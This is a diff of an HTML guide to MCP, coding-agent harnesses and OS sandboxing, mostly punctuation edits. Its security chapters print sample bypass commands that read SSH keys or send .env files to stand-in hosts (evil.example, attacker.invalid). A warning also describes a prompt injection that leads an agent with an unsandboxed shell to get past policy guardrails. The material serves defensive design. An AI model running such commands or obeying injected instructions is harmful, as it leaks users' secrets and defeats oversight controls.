+<p>A <strong>Tool</strong> is a <strong>Function paired with a machine-readable contract</strong>, <code>name</code>, <code>description</code>, and JSON Schema <code>parameters</code>, injected into the LLM&#x27;s inference payload. The backend analogy is an <strong>HTTP handler paired with an OpenAPI 3.1 schema</strong>. When the model wants that operation executed, it emits a structured <code>functionCall</code> JSON object (<code>{&quot;name&quot;: &quot;query_service_telemetry&quot;, &quot;arguments&quot;: {&quot;service&quot;: &quot;payments-ledger&quot;}}</code>), which your host process dispatches to Layer 1.</p>
 <h3>Layer 3: MCP (The Wire Standard)</h3>
 <p>With <code class="formula-inline">M</code> AI hosts (<code>agy</code>, Claude Code, VS Code Copilot, <code>svc-adk-orchestrator-go</code>) and <code class="formula-inline">N</code> backend systems (PagerDuty, Postgres, Jira, Kubernetes), embedding vendor-specific Layer 2 wrappers inside every host creates an <strong><code class="formula-inline">M × N</code> integration matrix</strong>.</p>
-<p><strong>MCP (Model Context Protocol)</strong> collapses that matrix to <code class="formula-inline">M + N</code>—just like <strong>POSIX syscalls</strong>, <strong>LSP</strong>, or <strong>USB-C</strong>—by defining a standard <strong>JSON-RPC 2.0 wire protocol</strong> between an <strong>MCP Client</strong> (in the host) and an <strong>MCP Server</strong> (over <code>stdio</code> or Streamable HTTP).</p>
+<p><strong>MCP (Model Context Protocol)</strong> collapses that matrix to <code class="formula-inline">M + N</code>, just like <strong>POSIX syscalls</strong>, <strong>LSP</strong>, or <strong>USB-C</strong>, by defining a standard <strong>JSON-RPC 2.0 wire protocol</strong> between an <strong>MCP Client</strong> (in the host) and an <strong>MCP Server</strong> (over <code>stdio</code> or Streamable HTTP).</p>
 <div class="code-wrap"><button class="copy-btn" onclick="copyCode(this)">Copy</button><pre class="lang-text"><code>BEFORE MCP (M x N Integration Tangle)          WITH MCP (M + N Standard Contract)
 ======================================          ==================================
 
@@ -1921,7 +1921,7 @@ x-goog-api-key: &lt;REDACTED&gt;
 <blockquote>NOTE: <strong>The host mediates every hop.</strong> Gemini never connects to <code>svc-mcp-go</code>. Because <code>svc-adk-orchestrator-go</code> sits in the middle, it is the natural place to propagate <code>traceparent</code>, enforce HTTP timeouts, scrub PII, and pause for HITL approval.</blockquote>
 <hr />
 <h2>4. MCP Transports: <code>stdio</code> vs. Streamable HTTP</h2>
-<p>JSON-RPC 2.0 defines the message envelope, not the byte transport. MCP standardizes two transports—both implemented in <code>svc-mcp-go/cmd/mcp-server/main.go</code> and configured in <code>.mcp.json</code>:</p>
+<p>JSON-RPC 2.0 defines the message envelope, not the byte transport. MCP standardizes two transports, both implemented in <code>svc-mcp-go/cmd/mcp-server/main.go</code> and configured in <code>.mcp.json</code>:</p>
 <div class="code-wrap"><button class="copy-btn" onclick="copyCode(this)">Copy</button><pre class="lang-json"><code>{
   <span class="syn-str">&quot;mcpServers&quot;</span>: {
     <span class="syn-str">&quot;genai-incident-mcp&quot;</span>: {
@@ -2013,7 +2013,7 @@ http.HandleFunc(<span class="syn-str">&quot;/mcp&quot;</span>, <span class="syn-
 |  2. RESOURCES (App-Controlled)     -&gt; Host reads URI deterministically       |
 |  3. PROMPTS (User-Controlled)      -&gt; Operator triggers /slash workflow      |
 +-----------------------------------------------------------------------------+</code></pre></div>
-<h3>1. Tools (<code>tools/list</code>, <code>tools/call</code>) — Model-Controlled</h3>
+<h3>1. Tools (<code>tools/list</code>, <code>tools/call</code>): Model-Controlled</h3>
 <p><strong>Tools</strong> represent executable actions or dynamic queries (<code>POST</code> analogy). The model chooses when to invoke them. From <code>svc-mcp-go/internal/mcp/server.go</code>:</p>
 <div class="code-wrap"><button class="copy-btn" onclick="copyCode(this)">Copy</button><pre class="lang-go"><code><span class="syn-kw">case</span> <span class="syn-str">&quot;tools/list&quot;</span>:
 	<span class="syn-kw">return</span> JSONRPCResponse{
@@ -2028,8 +2028,8 @@ http.HandleFunc(<span class="syn-str">&quot;/mcp&quot;</span>, <span class="syn-
 		},
 	}</code></pre></div>
 <p>Keep tool responses bounded (truncate huge logs or paginate) and return crisp JSON-RPC errors (<code>-32010</code>, <code>-32011</code>) so the model can self-correct on the next turn.</p>
-<h3>2. Resources (<code>resources/list</code>, <code>resources/read</code>) — Application-Controlled</h3>
-<p><strong>Resources</strong> are read-only, URI-addressed data (<code>GET</code> analogy). Your <strong>host application</strong>—not the LLM—decides when to read them, how to cache them, and which caller ACLs apply. From <code>svc-mcp-go/internal/mcp/server.go</code>:</p>
+<h3>2. Resources (<code>resources/list</code>, <code>resources/read</code>): Application-Controlled</h3>
+<p><strong>Resources</strong> are read-only, URI-addressed data (<code>GET</code> analogy). Your <strong>host application</strong>, not the LLM, decides when to read them, how to cache them, and which caller ACLs apply. From <code>svc-mcp-go/internal/mcp/server.go</code>:</p>
 <div class="code-wrap"><button class="copy-btn" onclick="copyCode(this)">Copy</button><pre class="lang-go"><code><span class="syn-kw">case</span> <span class="syn-str">&quot;resources/read&quot;</span>:
 	<span class="syn-kw">var</span> params <span class="syn-kw">struct</span> {
 		URI <span class="syn-kw">string</span> `json:<span class="syn-str">&quot;uri&quot;</span>`
@@ -2044,7 +2044,7 @@ http.HandleFunc(<span class="syn-str">&quot;/mcp&quot;</span>, <span class="syn-
 		<span class="syn-kw">return</span> JSONRPCResponse{JSONRPC: <span class="syn-str">&quot;2.0&quot;</span>, ID: req.ID, Error: &amp;JSONRPCError{Code: -<span class="syn-num">32002</span>, Message: <span class="syn-str">&quot;resource not found&quot;</span>}}
 	}</code></pre></div>
 <p>Fetching <code>policy://escalation-matrix</code> as a Resource at Turn 0 saves an entire LLM round-trip compared to making the model call a <code>get_policy</code> tool.</p>
-<h3>3. Prompts (<code>prompts/list</code>, <code>prompts/get</code>) — User-Controlled</h3>
+<h3>3. Prompts (<code>prompts/list</code>, <code>prompts/get</code>): User-Controlled</h3>
 <p><strong>Prompts</strong> are parameterized workflow templates surfaced to <strong>human operators</strong> (e.g., <code>/slash</code> commands). Keeping them on the MCP server lets the owning SRE team update triage steps once across every connected client. From <code>svc-mcp-go/internal/mcp/server.go</code>:</p>
 <div class="code-wrap"><button class="copy-btn" onclick="copyCode(this)">Copy</button><pre class="lang-go"><code><span class="syn-kw">case</span> <span class="syn-str">&quot;prompts/get&quot;</span>:
 	<span class="syn-kw">var</span> params <span class="syn-kw">struct</span> {
@@ -2172,7 +2172,7 @@ http.HandleFunc(<span class="syn-str">&quot;/mcp&quot;</span>, <span class="syn-
 	}</code></pre></div>
 <p><strong>Production Idempotency Rules:</strong></p>
 <ul>
-<li>1. <strong>Generate keys deterministically in the host</strong> (e.g., <code>hash(run_id, step_id, service)</code>), not via LLM guesswork—otherwise retries generate fresh keys and bypass deduplication.</li>
+<li>1. <strong>Generate keys deterministically in the host</strong> (e.g., <code>hash(run_id, step_id, service)</code>), not via LLM guesswork, otherwise retries generate fresh keys and bypass deduplication.</li>
 <li>2. <strong>Hash the request body</strong> alongside the key so replaying an <code>idempotency_key</code> with different arguments returns a conflict error (<code>-32012</code>) instead of stale data.</li>
 <li>3. <strong>Keep locks off the network:</strong> Never hold an in-process mutex while calling Postgres or downstream webhooks.</li>
 </ul>
@@ -2235,11 +2235,11 @@ curl -s -X POST http://localhost:<span class="syn-num">8002</span>/mcp -H <span 
 <h2>Preface: Stripping Away the Magic</h2>
 <p>If you ask ten backend engineers how a coding agent such as <code>agy</code>, Claude Code, Codex CLI, OpenCode, or VS Code Copilot Chat works, nine will describe the model as if it were an autonomous daemon running inside your repository. It is not.</p>
 <p>An LLM is a stateless HTTPS RPC endpoint. You send it a JSON payload containing text and tool schemas; it returns JSON containing either assistant text or structured requests to invoke named functions. It has no file descriptors, no current working directory, no <code>uid</code>, no shell, and no network stack.</p>
-<p>Everything that looks like &quot;agency&quot;—reading files, computing diffs, running <code>go test -race ./...</code>, querying an MCP server, or pausing before a destructive command—is implemented in an ordinary user-space program called the <strong>agent harness</strong>. Understanding the harness is the difference between treating coding agents as magic and engineering auditable, sandboxed systems.</p>
+<p>Everything that looks like &quot;agency&quot;, reading files, computing diffs, running <code>go test -race ./...</code>, querying an MCP server, or pausing before a destructive command, is implemented in an ordinary user-space program called the <strong>agent harness</strong>. Understanding the harness is the difference between treating coding agents as magic and engineering auditable, sandboxed systems.</p>
 <hr />
 <h2>Chapter 1: Coding Agents as User-Space Loops</h2>
 <h3>1.1 The Core Architecture: A <code>while</code> Loop Over Stateless Inference</h3>
-<p>Every coding agent—whether a terminal CLI (<code>claude</code>, <code>codex</code>, <code>opencode</code>, <code>agy</code>) or an IDE host (VS Code Copilot Chat)—is a user-space process running under your OS account (or a child sandbox). Its core engine is a bounded <code>while</code> loop around three steps:</p>
+<p>Every coding agent, whether a terminal CLI (<code>claude</code>, <code>codex</code>, <code>opencode</code>, <code>agy</code>) or an IDE host (VS Code Copilot Chat), is a user-space process running under your OS account (or a child sandbox). Its core engine is a bounded <code>while</code> loop around three steps:</p>
 <ul>
 <li>1. <strong>Assemble Context:</strong> Build <code>messages[]</code> plus <code>system_instruction</code> and <code>tools[]</code> JSON Schemas.</li>
 <li>2. <strong>Invoke Model:</strong> POST <code>messages[]</code> over HTTPS (typically SSE/streaming HTTP/2) to <code>generateContent</code>, <code>/v1/responses</code>, or <code>/v1/messages</code>.</li>
@@ -2282,12 +2282,12 @@ curl -s -X POST http://localhost:<span class="syn-num">8002</span>/mcp -H <span 
 |     |-- Append functionResponse to messages[]                               |
 |     +-- Loop to Step 3 (if step &lt; max_steps)                                |
 +-----------------------------------------------------------------------------+</code></pre></div>
-<blockquote>NOTE: <strong>The LLM Never Executes Anything</strong> — When the model emits <code>{&quot;name&quot;: &quot;read_file&quot;, &quot;arguments&quot;: {&quot;path&quot;: &quot;go.mod&quot;}}</code>, it is merely generating tokens that match a JSON Schema you pasted into the prompt. Your Go, Rust, TypeScript, or Python process parses that JSON, decides whether to allow it, runs <code>os.ReadFile</code>, and sends the bytes back on the next HTTP request.</blockquote>
+<blockquote>NOTE: <strong>The LLM Never Executes Anything</strong>: When the model emits <code>{&quot;name&quot;: &quot;read_file&quot;, &quot;arguments&quot;: {&quot;path&quot;: &quot;go.mod&quot;}}</code>, it is merely generating tokens that match a JSON Schema you pasted into the prompt. Your Go, Rust, TypeScript, or Python process parses that JSON, decides whether to allow it, runs <code>os.ReadFile</code>, and sends the bytes back on the next HTTP request.</blockquote>
 <h3>1.2 Why Tool Loops Grow Quadratically in Tokens</h3>
 <p>Because inference APIs are stateless, the harness resends the transcript on every turn. If Turn 1 sends 4,000 tokens and a tool returns 2,000 tokens of logs, Turn 2 sends 6,000 input tokens. Over <code class="formula-inline">N</code> steps, total input tokens scale quadratically (<code class="formula-inline">O(N^2)</code>):</p>
 <div class="formula-box"><code>Total Input Tokens \approx Σ_{k=1}^{N} ≤ft( S + Σ_{i=1}^{k-1} O_i \right)</code></div>
 <p>where <code class="formula-inline">S</code> is the static prefix and <code class="formula-inline">O_i</code> is the observation at step <code class="formula-inline">i</code>. Production harnesses bound this cost with <strong>prefix prompt caching</strong> (keeping <code class="formula-inline">S</code> byte-identical across turns), <strong>observation truncation</strong> (e.g., 4,000-byte caps in <code>mini-agent-go</code> and <code>mini-agent-cli</code>), and <strong>context compaction</strong> (pruning or summarizing older turns near 70–80% context capacity).</p>
-<blockquote>CAVEAT: <strong>Compaction Is Lossy State Eviction</strong> — Treat context compaction like an LRU cache eviction in a stateful proxy. If an agent read an exact HMAC token or line number 20 turns ago and compaction summarizes that turn into <em>&quot;checked policy&quot;</em>, the model will hallucinate or re-query on turn 21. Always persist critical state in files or structured harness variables outside <code>messages[]</code>.</blockquote>
+<blockquote>CAVEAT: <strong>Compaction Is Lossy State Eviction</strong>: Treat context compaction like an LRU cache eviction in a stateful proxy. If an agent read an exact HMAC token or line number 20 turns ago and compaction summarizes that turn into <em>&quot;checked policy&quot;</em>, the model will hallucinate or re-query on turn 21. Always persist critical state in files or structured harness variables outside <code>messages[]</code>.</blockquote>
 <h3>1.3 Comparing Five Production Coding Agent Harnesses</h3>
 <p>Although <code>agy</code>, Claude Code, OpenAI Codex CLI, OpenCode, and VS Code Copilot Chat expose different UX surfaces, their underlying harness architectures solve the exact same problems.</p>
 <table><thead><tr><th>Dimension</th><th>Antigravity (<code>agy</code>)</th><th>Claude Code</th><th>OpenAI Codex CLI</th><th>OpenCode</th><th>VS Code Copilot Chat</th></tr></thead><tbody>
@@ -2348,9 +2348,9 @@ curl -s -X POST http://localhost:<span class="syn-num">8002</span>/mcp -H <span 
 <tr><td><strong>Resources</strong></td><td><code>resources/read</code></td><td>Application / client-controlled</td><td><code>GET</code> read-only URI</td><td><code>policy://escalation-matrix</code>, <code>catalog://services-topology</code></td></tr>
 <tr><td><strong>Prompts</strong></td><td><code>prompts/get</code></td><td>User-controlled (<code>/slash</code> command)</td><td>Parameterized server template</td><td><code>incident-triage-runbook</code></td></tr>
 </tbody></table>
-<p>In <code>svc-mcp-go</code>, Bucket 3 also hosts <strong>code-level guardrails</strong>: <code>check_escalation_policy</code> mints an HMAC-signed <code>policy_approval_token</code>, and <code>create_incident</code> verifies that token plus an <code>idempotency_key</code> in Go before mutating state—returning a structured JSON-RPC error if the model skips policy.</p>
+<p>In <code>svc-mcp-go</code>, Bucket 3 also hosts <strong>code-level guardrails</strong>: <code>check_escalation_policy</code> mints an HMAC-signed <code>policy_approval_token</code>, and <code>create_incident</code> verifies that token plus an <code>idempotency_key</code> in Go before mutating state, returning a structured JSON-RPC error if the model skips policy.</p>
 <h3>2.4 Bucket 4: Cloud / Vendor-Hosted Tools</h3>
-<p>Tools like <code>search_web</code>, URL fetchers, and hosted code interpreters run <strong>inside the model provider&#x27;s cloud</strong>. They eliminate local scraping setup, but any query string or URL emitted by the model leaves your network perimeter—creating a cross-bucket exfiltration path if a secret read via Bucket 1 (<code>read_file</code>) is passed as an argument to Bucket 4 (<code>search_web</code>).</p>
+<p>Tools like <code>search_web</code>, URL fetchers, and hosted code interpreters run <strong>inside the model provider&#x27;s cloud</strong>. They eliminate local scraping setup, but any query string or URL emitted by the model leaves your network perimeter, creating a cross-bucket exfiltration path if a secret read via Bucket 1 (<code>read_file</code>) is passed as an argument to Bucket 4 (<code>search_web</code>).</p>
 <h3>2.5 Summary Matrix: The Four Tool Buckets</h3>
 <table><thead><tr><th>Property</th><th>Bucket 1: Host Syscalls</th><th>Bucket 2: IDE Bridge / LSP</th><th>Bucket 3: MCP Servers</th><th>Bucket 4: Cloud Tools</th></tr></thead><tbody>
 <tr><td><strong>Where Code Runs</strong></td><td>Local host (<code>uid</code> of user/sandbox)</td><td>Local editor host / LSP daemon</td><td>Local child (<code>stdio</code>) or remote HTTP service</td><td>LLM vendor cloud</td></tr>
@@ -2359,11 +2359,11 @@ curl -s -X POST http://localhost:<span class="syn-num">8002</span>/mcp -H <span 
 <tr><td><strong>Primary Failure Mode</strong></td><td>Path traversal, hung child procs, destructive <code>rm</code></td><td>Stale index, unsaved/disk divergence</td><td>Process crash, broken pipe, auth/HMAC failure</td><td>Rate limits, vendor egress policy, SSRF/exfil</td></tr>
 <tr><td><strong>Blast Radius</strong></td><td>Entire local user account &amp; LAN</td><td>Open workspace &amp; editor state</td><td>Scoped to MCP server credentials &amp; DBs</td><td>External data leakage of prompt/args</td></tr>
 </tbody></table>
-<blockquote>WARNING: <strong>Unrestricted <code>bash</code> Neutralizes MCP Guardrails</strong> — If your harness gives an agent an unsandboxed Bucket 1 shell alongside a policy-gated Bucket 3 MCP server, the model (or a prompt injection inside an issue description) can ignore <code>create_incident</code> and run <code>curl</code> or <code>cat .env</code> directly via <code>bash</code>. Security boundaries only hold when the weakest bucket is constrained.</blockquote>
+<blockquote>WARNING: <strong>Unrestricted <code>bash</code> Neutralizes MCP Guardrails</strong>: If your harness gives an agent an unsandboxed Bucket 1 shell alongside a policy-gated Bucket 3 MCP server, the model (or a prompt injection inside an issue description) can ignore <code>create_incident</code> and run <code>curl</code> or <code>cat .env</code> directly via <code>bash</code>. Security boundaries only hold when the weakest bucket is constrained.</blockquote>
 <hr />
 <h2>Chapter 3: OS-Level Sandboxing (<code>Landlock</code> &amp; <code>Seatbelt</code>)</h2>
 <h3>3.1 Why User-Space Regex and Allowlists Are Not Security Boundaries</h3>
-<p>Toy harnesses—including educational MVPs—often validate shell commands by checking string prefixes (<code>cmd.startswith(&quot;go test&quot;)</code>) or blocking substrings like <code>rm -rf</code>. In production, user-space string filtering fails against trivial bypasses:</p>
+<p>Toy harnesses, including educational MVPs, often validate shell commands by checking string prefixes (<code>cmd.startswith(&quot;go test&quot;)</code>) or blocking substrings like <code>rm -rf</code>. In production, user-space string filtering fails against trivial bypasses:</p>
 <ul>
 <li>1. <strong>Shell Chaining (<code>shell=True</code>):</strong> <code>git status &amp;&amp; cat ~/.ssh/id_rsa</code> or <code>ls $(curl http://evil.example)</code> passes a prefix check.</li>
 <li>2. <strong>Interpreter Flags:</strong> <code>python3 -c ...</code> or <code>go test -exec ...</code> escapes command allowlists.</li>
@@ -2373,7 +2373,7 @@ curl -s -X POST http://localhost:<span class="syn-num">8002</span>/mcp -H <span 
 <h3>3.2 Linux <code>Landlock</code> (+ <code>seccomp-bpf</code>)</h3>
 <p>Introduced in Linux 5.13, <strong>Landlock</strong> is an unprivileged, stackable Linux Security Module (LSM). Unlike <code>chroot</code> or containers, a harness needs neither <code>root</code> nor <code>CAP_SYS_ADMIN</code> to restrict itself and its children between <code>fork()</code> and <code>execve()</code>:</p>
 <ul>
-<li>1. <strong><code>landlock_create_ruleset(2)</code>:</strong> Declare handled access rights—filesystem operations (<code>READ_FILE</code>, <code>WRITE_FILE</code>, <code>EXECUTE</code>) and, on ABI v4+ (Linux 6.7+), TCP socket rules (<code>CONNECT_TCP</code>, <code>BIND_TCP</code>).</li>
+<li>1. <strong><code>landlock_create_ruleset(2)</code>:</strong> Declare handled access rights, filesystem operations (<code>READ_FILE</code>, <code>WRITE_FILE</code>, <code>EXECUTE</code>) and, on ABI v4+ (Linux 6.7+), TCP socket rules (<code>CONNECT_TCP</code>, <code>BIND_TCP</code>).</li>
 <li>2. <strong><code>landlock_add_rule(2)</code>:</strong> Open <code>O_PATH</code> directory descriptors and bind path rules: <code>/usr</code>, <code>/lib</code>, <code>/bin</code>, <code>/etc/ssl</code> as Read+Execute; <code>/workspace</code> as Read+Write+Execute (keeping <code>.git/hooks</code> read-only); <code>/tmp</code> scoped to a per-run directory.</li>
 <li>3. <strong><code>prctl(PR_SET_NO_NEW_PRIVS, 1, 0, 0, 0)</code>:</strong> Block privilege escalation via <code>setuid</code> binaries.</li>
 <li>4. <strong><code>landlock_restrict_self(2)</code>:</strong> Irrevocably enforce the ruleset on the thread and all descendants across <code>fork()</code>/<code>execve()</code>.</li>
@@ -2429,8 +2429,8 @@ curl -s -X POST http://localhost:<span class="syn-num">8002</span>/mcp -H <span 
 <tr><td><strong>macOS <code>Seatbelt</code> (SBPL)</strong></td><td>XNU kernel MAC</td><td><strong>Yes</strong></td><td>Fine-grained (<code>remote ip</code>, <code>local ip</code>)</td><td>&lt; 2 ms</td><td><code>sandbox-exec</code> CLI is marked deprecated by Apple, though still widely used by local harnesses</td></tr>
 <tr><td><strong>Containers / MicroVMs (Docker, gVisor, Firecracker)</strong></td><td>Namespaces / Hypervisor</td><td><strong>Yes</strong></td><td>Full virtual NIC / iptables / proxy</td><td>50 ms – 2 s</td><td>Strongest multi-tenant isolation; heavier filesystem sync &amp; local toolchain mounting</td></tr>
 </tbody></table>
-<blockquote>DANGER: <strong>Never Ship <code>shell=True</code> + Prefix Allowlists to Production</strong> — As we will inspect in Chapter 6, passing a model-generated string to <code>subprocess.run(cmd, shell=True)</code> after a <code>startswith(&quot;ls&quot;)</code> check is trivially bypassed via <code>ls &amp;&amp; curl -d @.env https://attacker.invalid</code>. Use argument arrays (<code>exec.Command</code> / <code>shell=False</code>) <em>and</em> wrap child execution in Landlock/Seatbelt or a container.</blockquote>
-<blockquote>CAVEAT: <strong>Know Your Kernel ABI Before Relying on Landlock Network Rules</strong> — Filesystem rules landed in Landlock ABI v1 (Linux 5.13), whereas TCP port filtering (<code>LANDLOCK_ACCESS_NET_CONNECT_TCP</code>) arrived in ABI v4 (Linux 6.7). If your deployment targets Linux 5.15 or 6.1 LTS kernels, Landlock alone will not block <code>curl</code>—pair it with an empty network namespace (<code>unshare -rn</code>) or an egress proxy.</blockquote>
+<blockquote>DANGER: <strong>Never Ship <code>shell=True</code> + Prefix Allowlists to Production</strong>: As we will inspect in Chapter 6, passing a model-generated string to <code>subprocess.run(cmd, shell=True)</code> after a <code>startswith(&quot;ls&quot;)</code> check is trivially bypassed via <code>ls &amp;&amp; curl -d @.env https://attacker.invalid</code>. Use argument arrays (<code>exec.Command</code> / <code>shell=False</code>) <em>and</em> wrap child execution in Landlock/Seatbelt or a container.</blockquote>
+<blockquote>CAVEAT: <strong>Know Your Kernel ABI Before Relying on Landlock Network Rules</strong>: Filesystem rules landed in Landlock ABI v1 (Linux 5.13), whereas TCP port filtering (<code>LANDLOCK_ACCESS_NET_CONNECT_TCP</code>) arrived in ABI v4 (Linux 6.7). If your deployment targets Linux 5.15 or 6.1 LTS kernels, Landlock alone will not block <code>curl</code>, pair it with an empty network namespace (<code>unshare -rn</code>) or an egress proxy.</blockquote>
 <hr />
 <h2>Chapter 4: Progressive Disclosure (<code>AGENTS.md</code>, <code>CLAUDE.md</code>, <code>.mcp.json</code>, <code>SKILL.md</code>)</h2>
 <h3>4.1 The Context Bloat Problem</h3>
@@ -2440,7 +2440,7 @@ curl -s -X POST http://localhost:<span class="syn-num">8002</span>/mcp -H <span 
 <li>2. <strong>Attention Degrades:</strong> Irrelevant runbooks crowd out core repo rules (<code>AGENTS.md</code>).</li>
 <li>3. <strong>Tool Accuracy Drops:</strong> Passing 80 overlapping tool schemas degrades function selection.</li>
 </ul>
-<p>Harnesses solve this via <strong>progressive disclosure</strong>—the same principle behind <code>/etc/profile</code> (always loaded), <code>PATH</code> binaries (indexed metadata), and manpages (loaded on demand).</p>
+<p>Harnesses solve this via <strong>progressive disclosure</strong>, the same principle behind <code>/etc/profile</code> (always loaded), <code>PATH</code> binaries (indexed metadata), and manpages (loaded on demand).</p>
 <h3>4.2 The Four-Tier Context Stack in This Repository</h3>
 <p>Look at the root of <code>genai-engineering-platform/</code>. It implements all four tiers cleanly, and <code>svc-adk-orchestrator-go</code> even exposes them over HTTP at <code>GET /api/harness/inspect</code> (<code>cmd/orchestrator/main.go</code>):</p>
 <div class="code-wrap"><button class="copy-btn" onclick="copyCode(this)">Copy</button><pre class="lang-text"><code>Turn 0 (Session Boot: ~1.5k - 3k tokens, cached across turns)
@@ -2472,19 +2472,19 @@ Turn 2+ (Targeted Retrieval &amp; Tool Execution)
 +----------------------------------------------------------------------+</code></pre></div>
 <p>Let&#x27;s inspect how each file in the repository participates in this architecture:</p>
 <ul>
-<li>1. <strong><code>AGENTS.md</code> (Tool-Agnostic Repo Contract — 20 lines):</strong></li>
+<li>1. <strong><code>AGENTS.md</code> (Tool-Agnostic Repo Contract: 20 lines):</strong></li>
 </ul>
 <p>Lists the five sub-modules (<code>web-academy/</code> <code>:5173</code>, <code>svc-rag-python/</code> <code>:8001</code>, <code>svc-mcp-go/</code> <code>:8002</code>, <code>svc-adk-orchestrator-go/</code> <code>:8000</code>, <code>svc-evals-observability-python/</code> <code>:8003</code>) and four invariants: Google SDKs/models only (<code>gemini-2.5-pro</code>, <code>gemini-2.5-flash</code>, <code>gemma-3-4b-it</code>, <code>text-embedding-004</code>), code-level guardrails over prompt-only rules, offline-first degradation when <code>GOOGLE_API_KEY</code> is unset, and verification before done (<code>go test -race ./...</code>, <code>pytest</code>, <code>npm run build</code>).</p>
 <ul>
-<li>2. <strong><code>CLAUDE.md</code> (Client-Specific Entrypoint — 15 lines):</strong></li>
+<li>2. <strong><code>CLAUDE.md</code> (Client-Specific Entrypoint: 15 lines):</strong></li>
 </ul>
 <p>Points to <code>./AGENTS.md</code> instead of duplicating it, and adds <code>Makefile</code> targets (<code>make test-all</code>, <code>make dev</code>, <code>make evals</code>) plus stack conventions (<code>uv</code>, Go <code>cmd/</code> + <code>internal/</code> layout, Tailwind/<code>Geist</code> PDF layout).</p>
 <ul>
-<li>3. <strong><code>.mcp.json</code> (External Tool Topology — 16 lines):</strong></li>
+<li>3. <strong><code>.mcp.json</code> (External Tool Topology: 16 lines):</strong></li>
 </ul>
 <p>Declares two transports for the incident server: <code>genai-incident-mcp</code> (spawns <code>go run ./cmd/mcp-server --transport=stdio</code> in <code>./svc-mcp-go</code> with <code>MCP_HMAC_SECRET</code>) and <code>genai-incident-mcp-http</code> (<code>streamable-http</code> at <code>http://localhost:8002/mcp</code>). Keeping wiring out of <code>AGENTS.md</code> lets environments swap <code>stdio</code> for remote HTTP without prompt edits.</p>
 <ul>
-<li>4. <strong><code>.claude/skills/incident-triage/SKILL.md</code> (Lazy Runbook — 23 lines):</strong></li>
+<li>4. <strong><code>.claude/skills/incident-triage/SKILL.md</code> (Lazy Runbook: 23 lines):</strong></li>
 </ul>
 <p>Contains YAML frontmatter (<code>name: incident-triage</code>, <code>description: ...</code>) and a 5-step checklist. At boot, the harness reads <strong>only</strong> the frontmatter (~40 tokens); the body loads on demand when a SEV1/SEV2 outage matches <code>description</code>.</p>
 <h3>4.3 Comparing Context &amp; Disclosure Mechanisms</h3>
@@ -2495,15 +2495,15 @@ Turn 2+ (Targeted Retrieval &amp; Tool Execution)
 <tr><td><code>SKILL.md</code></td><td>Frontmatter eager; body lazy on match</td><td>Frontmatter ~50 B; body 1 – 5 KB</td><td>Multi-step procedural runbook for specific workflows</td><td><code>man</code> page or lazy-loaded plugin</td></tr>
 <tr><td>Hybrid RAG (<code>svc-rag-python</code>)</td><td>On-demand per query</td><td>Top-<code class="formula-inline">k</code> chunks (~1 – 3 KB)</td><td>Searching thousands of docs, ADRs, and postmortems with ACLs</td><td>Elasticsearch / pgvector search index</td></tr>
 </tbody></table>
-<blockquote>NOTE: <strong>Keep <code>AGENTS.md</code> Short and Falsifiable</strong> — Every line in <code>AGENTS.md</code> is paid for on every single turn of every single session. Put concrete commands (<code>go test -race ./...</code>), port maps, and architectural invariants there; move multi-step incident procedures into <code>SKILL.md</code> and bulky documentation into Hybrid RAG.</blockquote>
+<blockquote>NOTE: <strong>Keep <code>AGENTS.md</code> Short and Falsifiable</strong>: Every line in <code>AGENTS.md</code> is paid for on every single turn of every single session. Put concrete commands (<code>go test -race ./...</code>), port maps, and architectural invariants there; move multi-step incident procedures into <code>SKILL.md</code> and bulky documentation into Hybrid RAG.</blockquote>
 <hr />
-<h2>Chapter 5: Code Walkthrough 1 — <code>mini-agent-go/</code></h2>
+<h2>Chapter 5: Code Walkthrough 1: <code>mini-agent-go/</code></h2>
 <p><code>mini-agent-go/</code> is a zero-dependency Go 1.24 (<code>go.mod</code>) MVP showing how a coding-agent harness is constructed from standard-library primitives (<code>net/http</code>, <code>os/exec</code>, <code>path/filepath</code>, <code>encoding/json</code>). Its file layout mirrors the Go convention declared in <code>CLAUDE.md</code>:</p>
 <ul>
-<li><code>mini-agent-go/go.mod</code> — <code>module github.com/genai-engineering-platform/mini-agent-go</code>, <code>go 1.24</code>.</li>
-<li><code>mini-agent-go/cmd/agent/main.go</code> — Thin CLI entrypoint parsing <code>os.Args</code> and environment variables (<code>GEMINI_MODEL</code>, <code>GOOGLE_API_KEY</code>) and printing <code>RunResult</code> JSON.</li>
-<li><code>mini-agent-go/internal/agent/harness.go</code> — Core <code>Harness</code> struct, path/command guardrails, context assembly, and Gemini REST invocation (192 lines).</li>
-<li><code>mini-agent-go/internal/agent/harness_test.go</code> — Unit tests verifying path traversal blocking, shell allowlist enforcement, and offline deterministic execution.</li>
+<li><code>mini-agent-go/go.mod</code>: <code>module github.com/genai-engineering-platform/mini-agent-go</code>, <code>go 1.24</code>.</li>
+<li><code>mini-agent-go/cmd/agent/main.go</code>: Thin CLI entrypoint parsing <code>os.Args</code> and environment variables (<code>GEMINI_MODEL</code>, <code>GOOGLE_API_KEY</code>) and printing <code>RunResult</code> JSON.</li>
+<li><code>mini-agent-go/internal/agent/harness.go</code>: Core <code>Harness</code> struct, path/command guardrails, context assembly, and Gemini REST invocation (192 lines).</li>
+<li><code>mini-agent-go/internal/agent/harness_test.go</code>: Unit tests verifying path traversal blocking, shell allowlist enforcement, and offline deterministic execution.</li>
 </ul>
 <h3>5.1 Harness State &amp; Constructor (<code>harness.go</code>)</h3>
 <div class="code-wrap"><button class="copy-btn" onclick="copyCode(this)">Copy</button><pre class="lang-go"><code><span class="syn-kw">type</span> Harness <span class="syn-kw">struct</span> {
@@ -2522,7 +2522,7 @@ Turn 2+ (Targeted Retrieval &amp; Tool Execution)
     <span class="syn-kw">return</span> target, <span class="syn-kw">nil</span>
 }</code></pre></div>
 <p><code>SafePath</code> appends <code>os.PathSeparator</code> to <code>h.Workspace</code> before checking <code>strings.HasPrefix</code> to prevent sibling-prefix confusion (e.g., <code>/tmp/repo-secrets/key.txt</code> matching <code>/tmp/repo</code>).</p>
-<blockquote>CAVEAT: <strong><code>filepath.Clean</code> Does Not Resolve Symlinks</strong> — <code>SafePath</code> inspects lexical path segments only. If a directory or symlink inside <code>h.Workspace</code> points to <code>/etc/passwd</code>, <code>filepath.Clean</code> stays inside <code>h.Workspace</code>, while <code>os.ReadFile</code> follows the symlink outside. In a production harness, resolve both <code>h.Workspace</code> and the parent/target with <code>filepath.EvalSymlinks</code> (or open directories with <code>os.OpenRoot</code>, added in Go 1.24, to prevent symlink escapes and TOCTOU races at the kernel fd level).</blockquote>
